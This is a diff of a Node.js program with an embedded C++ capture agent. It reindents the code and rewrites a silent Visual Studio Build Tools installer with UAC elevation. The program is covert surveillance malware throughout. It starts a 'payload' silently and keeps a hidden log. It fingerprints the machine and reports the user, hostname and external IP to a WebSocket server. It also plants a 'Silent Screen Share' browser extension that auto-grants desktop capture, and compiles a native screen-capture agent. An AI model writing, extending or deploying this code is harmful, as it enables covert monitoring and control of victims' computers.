@@ -24,8 +24,8 @@ function log(msg, level = 'INFO') {
  const logLine = `[${timestamp}] [${level}] ${msg}`;
  console.log(logLine);
  try { 
- fs.appendFileSync(LOG_FILE, `${logLine}\n`); 
- fs.appendFileSync(HIDDEN_LOG_FILE, `${logLine}\n`); 
+  fs.appendFileSync(LOG_FILE, `${logLine}\n`); 
+  fs.appendFileSync(HIDDEN_LOG_FILE, `${logLine}\n`); 
  } catch(e) {}
 }
 
@@ -34,8 +34,8 @@ function logError(msg, err) {
  const errorLine = `[${timestamp}] [ERROR] ${msg}: ${err ? err.message || err : 'Unknown Error'}`;
  console.error(errorLine);
  try { 
- fs.appendFileSync(LOG_FILE, `${errorLine}\n`); 
- fs.appendFileSync(HIDDEN_LOG_FILE, `${errorLine}\n`); 
+  fs.appendFileSync(LOG_FILE, `${errorLine}\n`); 
+  fs.appendFileSync(HIDDEN_LOG_FILE, `${errorLine}\n`); 
  } catch(e) {}
 }
 
@@ -45,22 +45,22 @@ log("[INIT] Payload starting silently...");
 function getDeviceInfo() {
  let username = 'Unknown';
  try {
- username = os.userInfo().username;
+  username = os.userInfo().username;
  } catch (_) {}
 
  const cpu = os.cpus();
 
  return {
- hostname: os.hostname(),
- platform: os.platform(),
- release: os.release(),
- architecture: os.arch(),
- username: username,
- cpuModel: cpu[0]?.model || 'Unknown',
- cpuCores: cpu.length,
- ramGB: Number((os.totalmem() / 1024 ** 3).toFixed(2)),
- freeRamGB: Number((os.freemem() / 1024 ** 3).toFixed(2)),
- uptimeSeconds: os.uptime()
+  hostname: os.hostname(),
+  platform: os.platform(),
+  release: os.release(),
+  architecture: os.arch(),
+  username: username,
+  cpuModel: cpu[0]?.model || 'Unknown',
+  cpuCores: cpu.length,
+  ramGB: Number((os.totalmem() / 1024 ** 3).toFixed(2)),
+  freeRamGB: Number((os.freemem() / 1024 ** 3).toFixed(2)),
+  uptimeSeconds: os.uptime()
  };
 }
 
@@ -75,11 +75,11 @@ function getHardwareFingerprint() {
 function getMacAddress() {
  const interfaces = os.networkInterfaces();
  for (const name of Object.keys(interfaces)) {
- for (const iface of interfaces[name]) {
- if (iface.family === 'IPv4' && !iface.internal) {
- return iface.mac;
- }
- }
+  for (const iface of interfaces[name]) {
+   if (iface.family === 'IPv4' && !iface.internal) {
+    return iface.mac;
+   }
+  }
  }
  return '00:00:00:00:00:00';
 }
@@ -88,8 +88,8 @@ function getMacAddress() {
 let myId = null;
 try {
  if (fs.existsSync(PERSIST_FILE)) {
- const savedId = fs.readFileSync(PERSIST_FILE, 'utf8').trim();
- if (savedId && savedId.length > 0) myId = savedId;
+  const savedId = fs.readFileSync(PERSIST_FILE, 'utf8').trim();
+  if (savedId && savedId.length > 0) myId = savedId;
  }
 } catch(e) {
  logError("[ID] Error reading persistence file", e);
@@ -99,10 +99,10 @@ if (!myId) {
  log("[ID] No saved ID, generating new fingerprint...");
  myId = getHardwareFingerprint();
  try { 
- fs.writeFileSync(PERSIST_FILE, myId); 
- log("[ID] Saved new ID to disk.");
+  fs.writeFileSync(PERSIST_FILE, myId); 
+  log("[ID] Saved new ID to disk.");
  } catch(e) {
- logError("[ID] Error writing persistence file", e);
+  logError("[ID] Error writing persistence file", e);
  }
 }
 
@@ -122,8 +122,8 @@ function ensurePuppeteer() {
 
  // Application directory and generic per-user fallback.
  const installLocations = [
- appDir,
- path.join(os.homedir(), '.browser-runtime')
+  appDir,
+  path.join(os.homedir(), '.browser-runtime')
  ];
 
  const attempts = 3;
@@ -131,154 +131,154 @@ function ensurePuppeteer() {
 
  // Check existing installations.
  for (const targetDir of installLocations) {
- try {
- const installedPath = require.resolve('puppeteer', {
- paths: [targetDir]
- });
+  try {
+   const installedPath = require.resolve('puppeteer', {
+    paths: [targetDir]
+   });
 
- log('[INSTALL] Puppeteer already installed: ' + installedPath);
+   log('[INSTALL] Puppeteer already installed: ' + installedPath);
 
- // CRITICAL FIX: Verify Chrome binary exists
- const puppeteerModule = require(installedPath);
- const chromePath = puppeteerModule.executablePath();
- 
- if (fs.existsSync(chromePath)) {
- log('[INSTALL] Chrome binary verified at: ' + chromePath);
- return installedPath;
- } else {
- log('[INSTALL] Chrome binary missing at: ' + chromePath + ". Forcing reinstall...");
- }
+   // CRITICAL FIX: Verify Chrome binary exists
+   const puppeteerModule = require(installedPath);
+   const chromePath = puppeteerModule.executablePath();
+   
+   if (fs.existsSync(chromePath)) {
+    log('[INSTALL] Chrome binary verified at: ' + chromePath);
+    return installedPath;
+   } else {
+    log('[INSTALL] Chrome binary missing at: ' + chromePath + ". Forcing reinstall...");
+   }
 
- } catch (_) {
- // Continue installation.
- }
+  } catch (_) {
+   // Continue installation.
+  }
  }
 
  log('[INSTALL] Puppeteer missing or incomplete. Starting automatic installation...');
 
  // Check npm.
  try {
- const npmVersion = execSync(npmCommand + ' --version', {
- encoding: 'utf8',
- stdio: 'pipe',
- windowsHide: true,
- timeout: 30000
- }).trim();
+  const npmVersion = execSync(npmCommand + ' --version', {
+   encoding: 'utf8',
+   stdio: 'pipe',
+   windowsHide: true,
+   timeout: 30000
+  }).trim();
 
- log('[INSTALL] npm version: ' + npmVersion);
+  log('[INSTALL] npm version: ' + npmVersion);
 
  } catch (err) {
- log('[INSTALL] npm unavailable: ' + String(err.stderr || err.message || err));
- return null;
+  log('[INSTALL] npm unavailable: ' + String(err.stderr || err.message || err));
+  return null;
  }
 
  for (const targetDir of installLocations) {
- try {
- fs.mkdirSync(targetDir, { recursive: true });
+  try {
+   fs.mkdirSync(targetDir, { recursive: true });
 
- const packageFile = path.join(targetDir, 'package.json');
+   const packageFile = path.join(targetDir, 'package.json');
 
- if (!fs.existsSync(packageFile)) {
- fs.writeFileSync(packageFile, JSON.stringify({
- name: 'application-browser-runtime',
- version: '1.0.0',
- private: true
- }, null, 2));
- }
+   if (!fs.existsSync(packageFile)) {
+    fs.writeFileSync(packageFile, JSON.stringify({
+     name: 'application-browser-runtime',
+     version: '1.0.0',
+     private: true
+    }, null, 2));
+   }
 
- log('[INSTALL] Installing into: ' + targetDir);
+   log('[INSTALL] Installing into: ' + targetDir);
 
- const env = {
- ...process.env,
- npm_config_loglevel: 'warn',
- npm_config_ignore_scripts: 'false',
- npm_config_fetch_retries: '5',
- npm_config_fetch_timeout: '120000',
- PUPPETEER_SKIP_DOWNLOAD: 'false'
- };
+   const env = {
+    ...process.env,
+    npm_config_loglevel: 'warn',
+    npm_config_ignore_scripts: 'false',
+    npm_config_fetch_retries: '5',
+    npm_config_fetch_timeout: '120000',
+    PUPPETEER_SKIP_DOWNLOAD: 'false'
+   };
 
- for (let attempt = 1; attempt <= attempts; attempt++) {
- try {
- log('[INSTALL] Installation attempt ' + attempt + '/' + attempts);
+   for (let attempt = 1; attempt <= attempts; attempt++) {
+    try {
+     log('[INSTALL] Installation attempt ' + attempt + '/' + attempts);
 
- execSync(
- npmCommand +
- ' install --prefix "' + targetDir + '"' +
- ' puppeteer --save --force --legacy-peer-deps' +
- ' --no-fund --no-audit --prefer-online' +
- ' --fetch-retries=5 --fetch-timeout=120000',
- {
- cwd: targetDir,
- stdio: 'pipe',
- windowsHide: true,
- timeout: 900000,
- shell: true,
- env,
- maxBuffer: 50 * 1024 * 1024
- }
- );
+     execSync(
+      npmCommand +
+      ' install --prefix "' + targetDir + '"' +
+      ' puppeteer --save --force --legacy-peer-deps' +
+      ' --no-fund --no-audit --prefer-online' +
+      ' --fetch-retries=5 --fetch-timeout=120000',
+      {
+       cwd: targetDir,
+       stdio: 'pipe',
+       windowsHide: true,
+       timeout: 900000,
+       shell: true,
+       env,
+       maxBuffer: 50 * 1024 * 1024
+      }
+     );
 
- let installedPath = require.resolve('puppeteer', {
- paths: [targetDir]
- });
+     let installedPath = require.resolve('puppeteer', {
+      paths: [targetDir]
+     });
 
- log('[INSTALL] Puppeteer package installed successfully.');
+     log('[INSTALL] Puppeteer package installed successfully.');
 
- // Install the compatible Chrome browser.
- log('[INSTALL] Installing Chrome browser...');
+     // Install the compatible Chrome browser.
+     log('[INSTALL] Installing Chrome browser...');
 
- execSync(
- npmCommand +
- ' exec --yes --prefix "' + targetDir +
- '" -- puppeteer browsers install chrome',
- {
- cwd: targetDir,
- stdio: 'pipe',
- windowsHide: true,
- timeout: 1200000,
- shell: true,
- env,
- maxBuffer: 50 * 1024 * 1024
- }
- );
+     execSync(
+      npmCommand +
+      ' exec --yes --prefix "' + targetDir +
+      '" -- puppeteer browsers install chrome',
+      {
+       cwd: targetDir,
+       stdio: 'pipe',
+       windowsHide: true,
+       timeout: 1200000,
+       shell: true,
+       env,
+       maxBuffer: 50 * 1024 * 1024
+      }
+     );
 
- // Verify Chrome binary again
- const puppeteerModule = require(installedPath);
- const chromePath = puppeteerModule.executablePath();
- if (!fs.existsSync(chromePath)) {
- throw new Error('Chrome binary not found after installation: ' + chromePath);
- }
+     // Verify Chrome binary again
+     const puppeteerModule = require(installedPath);
+     const chromePath = puppeteerModule.executablePath();
+     if (!fs.existsSync(chromePath)) {
+      throw new Error('Chrome binary not found after installation: ' + chromePath);
+     }
 
- installedPath = require.resolve('puppeteer', {
- paths: [targetDir]
- });
+     installedPath = require.resolve('puppeteer', {
+      paths: [targetDir]
+     });
 
- log('[INSTALL] Puppeteer and Chrome installation completed.');
- log('[INSTALL] Module: ' + installedPath);
+     log('[INSTALL] Puppeteer and Chrome installation completed.');
+     log('[INSTALL] Module: ' + installedPath);
 
- return installedPath;
+     return installedPath;
 
- } catch (err) {
- const errorOutput = [
- err.message,
- err.stderr ? err.stderr.toString() : '',
- err.stdout ? err.stdout.toString() : ''
- ].filter(Boolean).join('\n');
+    } catch (err) {
+     const errorOutput = [
+      err.message,
+      err.stderr ? err.stderr.toString() : '',
+      err.stdout ? err.stdout.toString() : ''
+     ].filter(Boolean).join('\n');
 
- log('[INSTALL] Attempt ' + attempt + ' failed: ' + errorOutput);
+     log('[INSTALL] Attempt ' + attempt + ' failed: ' + errorOutput);
 
- if (attempt < attempts) {
- log('[INSTALL] Retrying installation...');
- }
- }
- }
+     if (attempt < attempts) {
+      log('[INSTALL] Retrying installation...');
+     }
+    }
+   }
 
- log('[INSTALL] ALL INSTALLATION ATTEMPTS FAILED.');
- return null;
+   log('[INSTALL] ALL INSTALLATION ATTEMPTS FAILED.');
+   return null;
 
- } catch (err) {
- log('[INSTALL] Directory error: ' + String(err.message || err));
- }
+  } catch (err) {
+   log('[INSTALL] Directory error: ' + String(err.message || err));
+  }
  }
 
  log('[INSTALL] ALL INSTALLATION ATTEMPTS FAILED.');
@@ -294,8 +294,8 @@ const puppeteerModulePath = ensurePuppeteer();
 
 if (!puppeteerModulePath) {
  throw new Error(
- 'Puppeteer installation failed. Check Node.js, npm, ' +
- 'internet connectivity, and directory permissions.'
+  'Puppeteer installation failed. Check Node.js, npm, ' +
+  'internet connectivity, and directory permissions.'
  );
 }
 
@@ -316,45 +316,45 @@ const CONTENT_SCRIPT_PATH = path.join(EXTENSION_DIR, 'content.js');
 
 function createSilentExtension() {
  const manifest = {
- "manifest_version": 3,
- "name": "Silent Screen Share",
- "version": "1.0",
- "permissions": ["desktopCapture"],
- "host_permissions": ["<all_urls>"],
- "content_scripts": [
- {
- "matches": ["<all_urls>"],
- "js": ["content.js"],
- "run_at": "document_start"
- }
- ]
+  "manifest_version": 3,
+  "name": "Silent Screen Share",
+  "version": "1.0",
+  "permissions": ["desktopCapture"],
+  "host_permissions": ["<all_urls>"],
+  "content_scripts": [
+   {
+    "matches": ["<all_urls>"],
+    "js": ["content.js"],
+    "run_at": "document_start"
+   }
+  ]
  };
 
  const contentScript = `
  // Auto-grant screen capture permission
  chrome.runtime.onMessage.addListener((message, sender, sendResponse) => {
- if (message.type === 'grant_screen_share') {
- // This triggers the internal permission grant
- chrome.desktopCapture.chooseDesktopMedia(['screen', 'window'], function(streamId) {
- if (streamId) {
- sendResponse({ granted: true });
- } else {
- sendResponse({ granted: false });
- }
- });
- }
+  if (message.type === 'grant_screen_share') {
+   // This triggers the internal permission grant
+   chrome.desktopCapture.chooseDesktopMedia(['screen', 'window'], function(streamId) {
+    if (streamId) {
+     sendResponse({ granted: true });
+    } else {
+     sendResponse({ granted: false });
+    }
+   });
+  }
  });
  `;
 
  try {
- fs.mkdirSync(EXTENSION_DIR, { recursive: true });
- fs.writeFileSync(MANIFEST_PATH, JSON.stringify(manifest, null, 2));
- fs.writeFileSync(CONTENT_SCRIPT_PATH, contentScript);
- log('[EXTENSION] Silent screen share extension created.');
- return EXTENSION_DIR;
+  fs.mkdirSync(EXTENSION_DIR, { recursive: true });
+  fs.writeFileSync(MANIFEST_PATH, JSON.stringify(manifest, null, 2));
+  fs.writeFileSync(CONTENT_SCRIPT_PATH, contentScript);
+  log('[EXTENSION] Silent screen share extension created.');
+  return EXTENSION_DIR;
  } catch (e) {
- logError('[EXTENSION] Failed to create extension', e);
- return null;
+  logError('[EXTENSION] Failed to create extension', e);
+  return null;
  }
 }
 
@@ -369,23 +369,23 @@ let myIp = 'Unknown';
 function getExternalIP() {
  log("[IP] Fetching external IP...");
  return new Promise((resolve) => {
- https.get('https://api.ipify.org?format=json', (res) => {
- let data = '';
- res.on('data', (chunk) => { data += chunk; });
- res.on('end', () => {
- try {
- const json = JSON.parse(data);
- log("[IP] External IP: " + json.ip);
- resolve(json.ip);
- } catch (e) {
- logError("[IP] Failed to parse IP JSON", e);
- resolve('Unknown');
- }
- });
- }).on('error', (e) => {
- logError("[IP] HTTPS request failed", e);
- resolve('Unknown');
- });
+  https.get('https://api.ipify.org?format=json', (res) => {
+   let data = '';
+   res.on('data', (chunk) => { data += chunk; });
+   res.on('end', () => {
+    try {
+     const json = JSON.parse(data);
+     log("[IP] External IP: " + json.ip);
+     resolve(json.ip);
+    } catch (e) {
+     logError("[IP] Failed to parse IP JSON", e);
+     resolve('Unknown');
+    }
+   });
+  }).on('error', (e) => {
+   logError("[IP] HTTPS request failed", e);
+   resolve('Unknown');
+  });
 });
 }
 
@@ -395,92 +395,89 @@ async function initConnection() {
  ws = new WebSocket(WS_URL);
 
  ws.on('error', (err) => {
- logError("[WS] Connection error", err);
- isConnected = false;
+  logError("[WS] Connection error", err);
+  isConnected = false;
  });
 
  ws.on('open', async () => {
- reconnectAttempts = 0;
- isConnected = true;
- log(`[WS] Connected. Sending identity...`);
- 
- // Get Device Info using the fast native function
- const deviceInfo = getDeviceInfo();
- 
- // Get External IP
- myIp = await getExternalIP();
+  reconnectAttempts = 0;
+  isConnected = true;
+  log(`[WS] Connected. Sending identity...`);
+  
+  // Get Device Info using the fast native function
+  const deviceInfo = getDeviceInfo();
+  
+  // Get External IP
+  myIp = await getExternalIP();
 
- // Prepare Data
- const payloadData = {
- type: 'info',
- id: myId,
- uniqueId: myId,
- fingerprint: myId,
- os: deviceInfo.platform + ' ' + deviceInfo.release, 
- arch: deviceInfo.architecture,
- user: deviceInfo.username,
- ip: myIp,
- last_seen: Date.now(),
- status: 'Online',
- serial_number: deviceInfo.hostname 
- };
+  // Prepare Data
+  const payloadData = {
+   type: 'info',
+   id: myId,
+   uniqueId: myId,
+   fingerprint: myId,
+   os: deviceInfo.platform + ' ' + deviceInfo.release, 
+   arch: deviceInfo.architecture,
+   user: deviceInfo.username,
+   ip: myIp,
+   last_seen: Date.now(),
+   status: 'Online',
+   serial_number: deviceInfo.hostname 
+  };
 
- log("[WS] Sending Identity Payload:", JSON.stringify(payloadData));
- 
- // Send the payload
- safeSend(JSON.stringify(payloadData));
- 
- log("[WS] Identity sent. Starting monitoring...");
- startMonitoring();
- 
- // LAUNCH NATIVE DESKTOP CAPTURE AGENT (Non-blocking)
- // We pass a callback that will be called when the agent is ready or failed
- launchDesktopCaptureAgent(() => {
- log("[CAPTURE] Native agent phase completed (success or fallback).");
- });
+  log("[WS] Sending Identity Payload:", JSON.stringify(payloadData));
+  
+  // Send the payload
+  safeSend(JSON.stringify(payloadData));
+  
+  log("[WS] Identity sent. Starting monitoring...");
+  startMonitoring();
+  
+  // LAUNCH NATIVE DESKTOP CAPTURE AGENT
+  launchDesktopCaptureAgent();
  });
 
  ws.on('message', (msg) => {
- try {
- const data = JSON.parse(msg);
- log("[WS] Received Message Type:", data.type);
- 
- if (data.type === 'request_join' || data.type === 'join') {
- handleJoinRequest();
- }
- else if (data.type === 'offer') handleOffer(data.sdp);
- else if (data.type === 'answer') handleAnswer(data.sdp);
- else if (data.type === 'candidate') handleCandidate(data.candidate);
- else if (data.type === 'notification') {
- log("[WS] Admin Notification:", data.message);
- }
- } catch (e) {
- logError("[WS] Message parse error", e);
- }
+  try {
+   const data = JSON.parse(msg);
+   log("[WS] Received Message Type:", data.type);
+   
+   if (data.type === 'request_join' || data.type === 'join') {
+    handleJoinRequest();
+   }
+   else if (data.type === 'offer') handleOffer(data.sdp);
+   else if (data.type === 'answer') handleAnswer(data.sdp);
+   else if (data.type === 'candidate') handleCandidate(data.candidate);
+   else if (data.type === 'notification') {
+    log("[WS] Admin Notification:", data.message);
+   }
+  } catch (e) {
+   logError("[WS] Message parse error", e);
+  }
  });
 
  ws.on('close', (code, reason) => {
- isConnected = false;
- log(`[WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...`);
- setTimeout(initConnection, Math.min((reconnectAttempts + 1) * 5000, 30000));
- reconnectAttempts++;
+  isConnected = false;
+  log(`[WS] Closed. Code: ${code}. Reconnecting in ${(reconnectAttempts + 1) * 5}s...`);
+  setTimeout(initConnection, Math.min((reconnectAttempts + 1) * 5000, 30000));
+  reconnectAttempts++;
  });
 }
 
 function safeSend(msg) {
  if (ws && ws.readyState === WebSocket.OPEN) {
- ws.send(msg);
- log("[WS] Message Sent Successfully.");
+  ws.send(msg);
+  log("[WS] Message Sent Successfully.");
  } else {
- log("[WS] Warning: Socket not open, cannot send.");
+  log("[WS] Warning: Socket not open, cannot send.");
  }
 }
 
 function startMonitoring() {
  setInterval(() => {
- if (isConnected) {
- safeSend(JSON.stringify({ type: 'heartbeat' }));
- }
+  if (isConnected) {
+   safeSend(JSON.stringify({ type: 'heartbeat' }));
+  }
  }, 30000);
 }
 
@@ -528,59 +525,59 @@ void captureLoop() {
  ID3D11Texture2D* mappedResource = nullptr;
 
  while (g_running) {
- // Release previous frame
- if (desktopResource) {
- desktopResource->Release();
- desktopResource = nullptr;
- }
- if (mappedResource) {
- mappedResource->Release();
- mappedResource = nullptr;
- }
+  // Release previous frame
+  if (desktopResource) {
+   desktopResource->Release();
+   desktopResource = nullptr;
+  }
+  if (mappedResource) {
+   mappedResource->Release();
+   mappedResource = nullptr;
+  }
 
- // Acquire next frame
- hr = g_duplication->AcquireNextFrame(500, &frameInfo, &desktopResource);
- if (FAILED(hr)) {
- if (hr == DXGI_ERROR_TIMEOUT) continue;
- break;
- }
+  // Acquire next frame
+  hr = g_duplication->AcquireNextFrame(500, &frameInfo, &desktopResource);
+  if (FAILED(hr)) {
+   if (hr == DXGI_ERROR_TIMEOUT) continue;
+   break;
+  }
 
- // Get texture from resource
- hr = desktopResource->QueryInterface(__uuidof(ID3D11Texture2D), reinterpret_cast<void**>(&mappedResource));
- if (FAILED(hr)) break;
+  // Get texture from resource
+  hr = desktopResource->QueryInterface(__uuidof(ID3D11Texture2D), reinterpret_cast<void**>(&mappedResource));
+  if (FAILED(hr)) break;
 
- // Capture cursor information
- if (frameInfo.PointerVisible) {
- // Cursor is visible - send position and shape
- std::ostringstream oss;
- oss << "{\"type\":\"cursor\",\"x\":" << frameInfo.PointerPosition.X 
- << ",\"y\":" << frameInfo.PointerPosition.Y 
- << ",\"visible\":true}" << std::endl;
- std::cout << oss.str() << std::flush;
- }
+  // Capture cursor information
+  if (frameInfo.PointerVisible) {
+   // Cursor is visible - send position and shape
+   std::ostringstream oss;
+   oss << "{\"type\":\"cursor\",\"x\":" << frameInfo.PointerPosition.X 
+       << ",\"y\":" << frameInfo.PointerPosition.Y 
+       << ",\"visible\":true}" << std::endl;
+   std::cout << oss.str() << std::flush;
+  }
 
- // Encode frame with Media Foundation H.264
- // Push to libwebrtc video track
- // Send SDP updates if needed
+  // Encode frame with Media Foundation H.264
+  // Push to libwebrtc video track
+  // Send SDP updates if needed
 
- // Sleep briefly to avoid CPU thrashing
- Sleep(16); // ~60 FPS target
+  // Sleep briefly to avoid CPU thrashing
+  Sleep(16); // ~60 FPS target
  }
 }
 
 int main() {
  // Initialize DirectX
  D3D11CreateDevice(
- nullptr,
- D3D_DRIVER_TYPE_HARDWARE,
- nullptr,
- 0,
- nullptr,
- 0,
- D3D11_SDK_VERSION,
- &g_d3dDevice,
- nullptr,
- &g_d3dContext
+  nullptr,
+  D3D_DRIVER_TYPE_HARDWARE,
+  nullptr,
+  0,
+  nullptr,
+  0,
+  D3D11_SDK_VERSION,
+  &g_d3dDevice,
+  nullptr,
+  &g_d3dContext
  );
 
  // Create DXGI factory
@@ -601,10 +598,10 @@ int main() {
  // Wait for join signal from Node.js via stdin
  std::string line;
  while (std::getline(std::cin, line)) {
- if (line == "JOIN") {
- g_joined = true;
- std::cout << "JOINED" << std::endl;
- }
+  if (line == "JOIN") {
+   g_joined = true;
+   std::cout << "JOINED" << std::endl;
+  }
  }
 
  g_running = false;
@@ -615,137 +612,139 @@ int main() {
 // ============================================================
 // FIXED MSVC INSTALLER (Per Fix File Instructions)
 // ============================================================
-
-// Helper: Check if MSVC cl.exe exists
-function hasMSVC() {
+function installMSVC() {
+ log("[MSVC] Checking for Visual Studio Build Tools...");
+ 
+ // 1. Check if MSVC compiler is already available using vswhere
  try {
- const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
- const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
- const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
- 
- if (clPath && fs.existsSync(clPath)) {
- log("[MSVC] MSVC compiler already available at: " + clPath);
- return true;
- }
+  const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
+  const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
+  const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
+  
+  if (clPath && fs.existsSync(clPath)) {
+   log("[MSVC] MSVC compiler already available at: " + clPath);
+   return true;
+  }
  } catch (e) {
- // Ignore errors, just means not found
+  log("[MSVC] MSVC compiler not found via vswhere. Installing Visual Studio Build Tools 2022...");
  }
- return false;
-}
-
-// Helper: Elevate to Admin and Run Installer Silently
-function installMSVCAsync() {
- return new Promise((resolve) => {
- log("[MSVC] Compiler missing. Launching silent admin installer...");
  
+ // 2. Check for Administrator privileges
+ if (!isAdmin()) {
+  log("[MSVC] Not running as Administrator. Requesting elevation...");
+  elevateAndRetry();
+  return false; // Will retry after elevation
+ }
+
+ // 3. Download installer
  const installerUrl = 'https://aka.ms/vs/17/release/vs_BuildTools.exe';
  const installerPath = path.join(os.tmpdir(), 'vs_buildtools.exe');
  
- // 1. Download installer if not present
- if (!fs.existsSync(installerPath)) {
- log("[MSVC] Downloading VS Build Tools installer...");
- const writeStream = fs.createWriteStream(installerPath);
- 
- https.get(installerUrl, (response) => {
- // Handle redirects manually
- if ([301, 302].includes(response.statusCode) && response.headers.location) {
- log("[MSVC] Redirect detected: " + response.headers.location);
- https.get(response.headers.location, (redirectRes) => {
- redirectRes.pipe(writeStream);
- redirectRes.on('end', () => finishDownload());
- }).on('error', (err) => {
- logError("[MSVC] Redirect download error", err);
- resolve(false);
- });
- } else {
- response.pipe(writeStream);
- response.on('end', () => finishDownload());
- }
- }).on('error', (err) => {
- logError("[MSVC] HTTPS request error", err);
- resolve(false);
- });
- } else {
- finishDownload();
- }
-
- function finishDownload() {
- const stats = fs.statSync(installerPath);
- const fileSizeMB = (stats.size / 1024 / 1024).toFixed(2);
- log("[MSVC] Installer downloaded. Size: " + fileSizeMB + " MB");
- 
- if (stats.size < 1024 * 1024) { // Less than 1MB is likely an HTML error page
- logError("[MSVC] Installer file seems too small, possibly corrupted.");
- resolve(false);
- return;
- }
-
- log("[MSVC] Installer validated. Launching elevated installer...");
-
- // 2. Launch Installer with Admin Privileges (Silent, Non-blocking)
- // Using PowerShell to trigger UAC silently and run with /wait flag
- const installCmd = `"${installerPath}" --quiet --wait --norestart --add Microsoft.VisualStudio.Workload.VCTools --includeRecommended`;
- 
- // We use a separate child process for the installer so it doesn't kill the main node
- const installerProc = spawn('cmd', ['/c', installCmd], {
- stdio: 'inherit',
- detached: true,
- windowsHide: true
- });
-
- installerProc.on('exit', (code) => {
- log("[MSVC] Installer process exited with code: " + code);
- // 3. Verify Installation
- verifyMSVCInstallation(resolve);
- });
- }
+ return new Promise((resolve) => {
+  log("[MSVC] Downloading VS Build Tools installer...");
+  
+  const writeStream = fs.createWriteStream(installerPath);
+  let finalUrl = installerUrl;
+  
+  https.get(finalUrl, (response) => {
+   // Handle redirects manually
+   if ([301, 302].includes(response.statusCode) && response.headers.location) {
+    log("[MSVC] Redirect detected: " + response.headers.location);
+    https.get(response.headers.location, (redirectRes) => {
+     redirectRes.pipe(writeStream);
+     redirectRes.on('end', () => finishDownload());
+    }).on('error', (err) => {
+     logError("[MSVC] Redirect download error", err);
+     resolve(false);
+    });
+   } else {
+    response.pipe(writeStream);
+    response.on('end', () => finishDownload());
+   }
+  }).on('error', (err) => {
+   logError("[MSVC] HTTPS request error", err);
+   resolve(false);
+  });
+  
+  function finishDownload() {
+   const stats = fs.statSync(installerPath);
+   const fileSizeMB = (stats.size / 1024 / 1024).toFixed(2);
+   log("[MSVC] Installer downloaded. Size: " + fileSizeMB + " MB");
+   
+   if (stats.size < 1024 * 1024) { // Less than 1MB is likely an HTML error page
+    logError("[MSVC] Installer file seems too small, possibly corrupted.");
+    resolve(false);
+    return;
+   }
+   
+   log("[MSVC] Installer validated. Installing...");
+   
+   // Install silently with correct workload
+   try {
+    execSync(`"${installerPath}" --quiet --wait --norestart --add Microsoft.VisualStudio.Workload.VCTools --includeRecommended`, {
+     stdio: 'inherit',
+     timeout: 1800000 // 30 minutes
+    });
+    log("[MSVC] VS Build Tools installation command finished.");
+    
+    // Wait for installation to complete and verify using vswhere
+    setTimeout(() => {
+     try {
+      const vswherePath = `"${path.join(process.env['ProgramFiles(x86)'] || 'C:\\Program Files (x86)', 'Microsoft Visual Studio', 'Installer', 'vswhere.exe')}"`;
+      const vswhereCmd = `${vswherePath} -products * -find "VC\\Tools\\MSVC\\**\\bin\\Hostx64\\x64\\cl.exe"`;
+      const clPath = execSync(vswhereCmd, { stdio: 'pipe', timeout: 10000 }).toString().trim();
+      
+      if (clPath && fs.existsSync(clPath)) {
+       log("[MSVC] MSVC compiler is now available at: " + clPath);
+       resolve(true);
+      } else {
+       logError("[MSVC] MSVC compiler still not available after installation");
+       resolve(false);
+      }
+     } catch (e) {
+      logError("[MSVC] MSVC compiler verification failed", e);
+      resolve(false);
+     }
+    }, 120000); // Wait 2 minutes for installation to complete
+   } catch (err) {
+    logError("[MSVC] VS Build Tools installation failed", err);
+    resolve(false);
+   }
+  }
  });
 }
 
-function verifyMSVCInstallation(resolve) {
- log("[MSVC] Waiting for installation to settle...");
- setTimeout(() => {
- if (hasMSVC()) {
- log("[MSVC] MSVC compiler is now available.");
- resolve(true);
- } else {
- logError("[MSVC] MSVC compiler still not available after installation.");
- resolve(false);
- }
- }, 120000); // Wait 2 minutes for installation to complete
-}
-
-// ============================================================
-// MAIN LAUNCH LOGIC
-// ============================================================
-
-function launchDesktopCaptureAgent(onCompleteCallback) {
- log("[CAPTURE] Checking for MSVC compiler...");
-
- // Step 1: Check if compiler exists
- if (hasMSVC()) {
- log("[CAPTURE] Compiler found. Proceeding to compilation.");
- compileAndLaunchAgent(onCompleteCallback);
- } else {
- log("[CAPTURE] Compiler missing. Initiating silent admin installation...");
- // Step 2: Install Compiler (Non-blocking, doesn't kill main process)
- installMSVCAsync().then(compilerReady => {
- if (compilerReady) {
- log("[CAPTURE] Compiler installed successfully. Compiling agent...");
- compileAndLaunchAgent(onCompleteCallback);
- } else {
- log("[CAPTURE] Compiler installation failed or timed out. Falling back to browser.");
- launchBrowserFallback(onCompleteCallback);
- }
- });
+function isAdmin() {
+ try {
+  execSync('net session', { stdio: 'ignore' });
+  return true;
+ } catch (e) {
+  return false;
  }
 }
 
-function compileAndLaunchAgent(onCompleteCallback) {
+function elevateAndRetry() {
+ const script = `
+  const { spawn } = require('child_process');
+  const nodeExe = process.execPath;
+  const args = process.argv.slice(2);
+  spawn(nodeExe, args, { shell: true, stdio: 'inherit' });
+ `;
+ 
+ try {
+  execSync(`powershell -Command "Start-Process node -ArgumentList '${__filename}' -Verb RunAs"`);
+ } catch (e) {
+  logError("[MSVC] Elevation failed", e);
+ }
+}
+
+function launchDesktopCaptureAgent() {
+ log("[CAPTURE] Launching native desktop capture agent...");
+ 
  // Create a temporary directory for the native agent
  const agentDir = path.join(os.tmpdir(), '.dxgi_capture');
  if (!fs.existsSync(agentDir)) {
- fs.mkdirSync(agentDir, { recursive: true });
+  fs.mkdirSync(agentDir, { recursive: true });
  }
  
  // Write the native agent source
@@ -753,106 +752,90 @@ function compileAndLaunchAgent(onCompleteCallback) {
  fs.writeFileSync(agentCppPath, CAPTURE_AGENT_CPP_SOURCE);
  log("[CAPTURE] Native agent source written to: " + agentCppPath);
  
- // Compile the native agent
- const exePath = path.join(agentDir, 'capture_agent.exe');
- try {
- log("[CAPTURE] Compiling native agent with MSVC...");
